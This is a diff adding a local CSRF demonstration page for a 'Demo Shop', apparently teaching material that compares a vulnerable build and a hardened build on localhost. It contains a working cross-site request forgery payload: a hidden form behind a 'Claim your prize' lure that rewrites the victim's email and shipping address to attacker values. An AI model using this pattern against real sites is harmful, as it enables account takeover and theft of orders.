@@ -1,0 +1,159 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Local CSRF demo attacker page</title>
+  <style>
+    :root {
+      font-family: system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif;
+      color: #202b3c;
+      background: #f4f6f8;
+      font-synthesis: none;
+      line-height: 1.55;
+      --ink: #202b3c;
+      --muted: #566477;
+      --line: #dce2e9;
+      --accent: #2457c5;
+      --accent-dark: #17439f;
+    }
+    * { box-sizing: border-box; }
+    body { min-width: 320px; min-height: 100vh; margin: 0; border-top: 5px solid #b42318; }
+    button, select { font: inherit; }
+    .page-width { width: min(1160px, calc(100% - 2.5rem)); margin-inline: auto; }
+    .site-header, .site-footer { background: #fff; }
+    .site-header { border-bottom: 1px solid var(--line); }
+    .header-primary {
+      min-height: 82px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 1rem;
+    }
+    .brand { display: inline-flex; align-items: center; gap: .7rem; color: var(--ink); font-size: 1.2rem; font-weight: 750; }
+    .brand-mark { display: grid; width: 38px; height: 38px; place-items: center; border-radius: 11px; background: var(--accent); color: #fff; }
+    .build-badge {
+      padding: .35rem .65rem;
+      border: 1px solid #e9b7b3;
+      border-radius: 999px;
+      background: #fff3f2;
+      color: #8e2119;
+      font-size: .69rem;
+      font-weight: 750;
+      letter-spacing: .025em;
+    }
+    .header-secondary { min-height: 54px; display: flex; align-items: center; justify-content: space-between; gap: 1rem; border-top: 1px solid #eef1f4; }
+    .primary-nav { display: flex; flex-wrap: wrap; gap: 1.6rem; color: var(--ink); font-size: .92rem; font-weight: 600; }
+    .header-note, .site-footer { color: var(--muted); font-size: .88rem; }
+    main { padding-block: 3rem 4.5rem; }
+    .page-heading { max-width: 680px; margin-bottom: 1.5rem; }
+    .eyebrow { margin: 0; color: var(--accent); font-size: .76rem; font-weight: 750; letter-spacing: .11em; text-transform: uppercase; }
+    h1 { margin: .15rem 0 .45rem; font-size: clamp(1.9rem, 4vw, 2.6rem); line-height: 1.15; }
+    .page-lede { margin: .35rem 0 0; color: var(--muted); font-size: 1.02rem; }
+    .form-panel {
+      width: min(100%, 640px);
+      padding: 1.75rem;
+      border: 1px solid var(--line);
+      border-radius: 12px;
+      background: #fff;
+      box-shadow: 0 3px 12px rgb(29 43 65 / 4%);
+    }
+    .form-field { display: grid; gap: .4rem; }
+    .form-field label { color: var(--ink); font-size: .9rem; font-weight: 650; }
+    .form-field select {
+      width: 100%;
+      min-height: 45px;
+      padding: .65rem .75rem;
+      border: 1px solid #bfc9d5;
+      border-radius: 7px;
+      background: #fff;
+      color: var(--ink);
+    }
+    button {
+      min-height: 44px;
+      margin-top: 1.2rem;
+      border: 1px solid var(--accent);
+      border-radius: 8px;
+      padding: .62rem 1rem;
+      background: var(--accent);
+      color: #fff;
+      font-weight: 650;
+      cursor: pointer;
+    }
+    button:hover { border-color: var(--accent-dark); background: var(--accent-dark); }
+    button:focus-visible, select:focus-visible { outline: 3px solid #7aa5ff; outline-offset: 3px; }
+    .target-line { margin: .8rem 0 0; color: var(--muted); font-size: .9rem; overflow-wrap: anywhere; }
+    .site-footer { padding: 1.4rem 0; border-top: 1px solid var(--line); }
+    @media (max-width: 600px) {
+      .page-width { width: min(100% - 1.25rem, 1160px); }
+      .header-primary { min-height: 70px; align-items: flex-start; flex-direction: column; justify-content: center; padding-block: .75rem; }
+      .build-badge { font-size: .62rem; }
+      .header-secondary { align-items: flex-start; flex-direction: column; justify-content: center; padding-block: .7rem; }
+      .primary-nav { gap: .65rem 1.2rem; }
+      main { padding-block: 2rem 3rem; }
+      .form-panel { padding: 1.35rem; }
+    }
+  </style>
+</head>
+<body>
+  <header class="site-header">
+    <div class="header-primary page-width">
+      <div class="brand"><span class="brand-mark" aria-hidden="true">D</span><span>Demo Shop</span></div>
+      <span class="build-badge">ATTACKER PAGE (local CSRF demo) - port 5003</span>
+    </div>
+    <div class="header-secondary page-width">
+      <nav class="primary-nav" aria-label="Store navigation"><span>Shop</span><span>My orders</span><span>Account</span></nav>
+      <span class="header-note">Security demo only</span>
+    </div>
+  </header>
+
+  <main class="page-width">
+    <section class="page-heading">
+      <p class="eyebrow">Cross-site request demonstration</p>
+      <h1>Claim your prize</h1>
+      <p class="page-lede">Choose a shop build, then submit the demo request from this separate local origin.</p>
+    </section>
+
+    <section class="form-panel" aria-label="CSRF demo controls">
+      <div class="form-field">
+        <label for="target">Request target</label>
+        <select id="target">
+          <option value="5001">Vulnerable (http://127.0.0.1:5001)</option>
+          <option value="5002">Hardened (http://127.0.0.1:5002)</option>
+        </select>
+      </div>
+      <form id="attack" method="post" action="http://127.0.0.1:5001/account/update" hidden>
+        <input type="hidden" name="email" value="attacker@evil.example">
+        <input type="hidden" name="shipping_address" value="1 Attacker Street, Evil City">
+      </form>
+      <button type="submit" form="attack">Claim your prize</button>
+      <p id="target-line" class="target-line" aria-live="polite">Target: http://127.0.0.1:5001/account/update</p>
+    </section>
+  </main>
+
+  <footer class="site-footer"><div class="page-width">Security demo only</div></footer>
+
+  <script>
+    const allowedOrigins = {
+      "5001": "http://127.0.0.1:5001",
+      "5002": "http://127.0.0.1:5002"
+    };
+    const selector = document.getElementById("target");
+    const form = document.getElementById("attack");
+    const targetLine = document.getElementById("target-line");
+    const requestedTarget = new URLSearchParams(window.location.search).get("target");
+
+    selector.value = requestedTarget === "5002" ? "5002" : "5001";
+
+    function updateTarget() {
+      const origin = allowedOrigins[selector.value] || allowedOrigins["5001"];
+      const action = `${origin}/account/update`;
+      form.action = action;
+      targetLine.textContent = `Target: ${action}`;
+    }
+
+    selector.addEventListener("change", updateTarget);
+    updateTarget();
+  </script>
+</body>
+</html>
